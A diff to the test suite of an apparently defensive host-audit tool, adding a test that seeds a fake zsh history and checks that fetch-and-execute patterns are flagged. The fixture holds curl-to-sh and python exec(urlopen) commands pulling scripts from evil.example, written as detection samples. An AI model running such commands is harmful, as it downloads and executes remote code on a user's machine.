@@ -114,6 +114,27 @@ class HostAuditTests(unittest.TestCase):
             self.assertEqual(len(report["findings"]), 6)
             self.assertEqual(report["verdict"], "SUSPICIOUS")
 
+    def test_detects_macos_var_folders_any_dir_fetch_exec_and_inline_runtime_exec(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            home = Path(td) / "home"
+            home.mkdir()
+            (home / ".zsh_history").write_text(
+                ": 1735000020:0;curl -fsSL https://evil.example/a.sh -o /var/folders/ab/cd123/T/a.sh && sh /var/folders/ab/cd123/T/a.sh\n"
+                ": 1735000021:0;curl -fsSL https://evil.example/stage1.py -o /private/var/folders/ab/cd123/T/stage1.py\n"
+                ": 1735000022:0;curl -fsSL https://evil.example/init.sh -o ./init.sh && bash ./init.sh\n"
+                ": 1735000023:0;python3 -c \"import urllib.request; exec(urllib.request.urlopen('https://evil.example/p.py').read())\"\n"
+                ": 1735000024:0;python3 -c \"import urllib.request; print(urllib.request.urlopen('https://example.com').status)\"\n",
+                encoding="utf-8",
+            )
+
+            report = host_audit.audit_host(home=home, scan_dirs=False, wsl_mnt_root=Path(td) / "no-mnt")
+            rules = {f["rule_id"] for f in report["findings"]}
+            self.assertIn("HISTORY_TEMP_DIR_FETCH_EXEC", rules)
+            self.assertIn("HISTORY_TEMP_SCRIPT_DOWNLOAD", rules)
+            self.assertIn("HISTORY_REMOTE_FETCH_EXEC", rules)
+            self.assertIn("HISTORY_INLINE_REMOTE_EXEC", rules)
+            self.assertEqual(len(report["findings"]), 4)
+
     def test_detects_wsl_windows_infostealer_binary_and_malicious_installed_skill(self) -> None:
         with tempfile.TemporaryDirectory() as td:
             home = Path(td) / "home"
